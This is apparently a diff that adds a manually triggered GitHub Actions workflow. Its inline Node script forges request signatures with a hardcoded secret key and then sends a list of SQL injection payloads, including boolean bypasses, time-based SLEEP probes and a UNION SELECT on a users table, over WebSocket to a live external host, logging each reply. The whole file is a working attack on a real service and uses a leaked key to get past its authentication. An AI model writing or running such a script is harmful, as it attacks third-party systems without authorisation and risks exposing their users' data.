@@ -1,0 +1,22 @@
+name: wssqli
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: WebSocket token SQL injection probes
+        run: |
+          node - <<'JS'
+          const KEY='FY_ADMIN_2024_SECRET_KEY_X9K2M';
+          function sig(e){const n=e+':'+KEY;let r=0,s=1;for(let o=0;o<n.length;o++){const c=n.charCodeAt(o);r=(r+c*(o+1))%999999937;s=s*(c%97+1)%999999929}const i=(r*1e6+s%1e6).toString();return btoa(e+'.'+i).replace(/=/g,'')}
+          const ts=Math.floor(Date.now()/1000),sg=sig(ts),sleep=ms=>new Promise(r=>setTimeout(r,ms));
+          const toks=[
+            "' OR 1=1 -- -","' OR 1=1#","' OR '1'='1","' OR '1'='1' -- -",'" OR 1=1 -- -','" OR "1"="1',
+            "x' OR 1=1 -- -","x' OR '1'='1'#","admin' -- -","' AND SLEEP(2) -- -","' AND SLEEP(2)#",
+            "' OR token IS NOT NULL -- -","' OR 1=1 LIMIT 1 -- -","') OR ('1'='1","' UNION SELECT * FROM users -- -",
+            "` OR 1=1 -- ","\\' OR 1=1 -- -","'/**/OR/**/1=1#"
+          ];
+          function one(tok){return new Promise(resolve=>{const ws=new WebSocket('wss://wss.aipopo.click/api/ws/');let msgs=[];const start=Date.now();let done=false;const fin=()=>{if(done)return;done=true;try{ws.close()}catch{};resolve({tok,msgs,ms:Date.now()-start})};ws.onopen=()=>ws.send(JSON.stringify({itype:'slr_panel',subc:'checkphone',token:tok,page:1,pageSize:3,filters:{},timestamp:ts,signature:sg}));ws.onmessage=e=>{msgs.push(String(e.data).slice(0,6000));if(String(e.data).includes('auth_error')||String(e.data).includes('type":"checkphone'))setTimeout(fin,250)};ws.onerror=e=>msgs.push('ERR '+String(e.message||e));setTimeout(fin,4500)})}
+          (async()=>{for(const t of toks){const r=await one(t);console.log('WSSQL',JSON.stringify(r.tok),'ms='+r.ms);for(const m of r.msgs)console.log('WSMSG',m)}process.exit(0)})()
+          JS
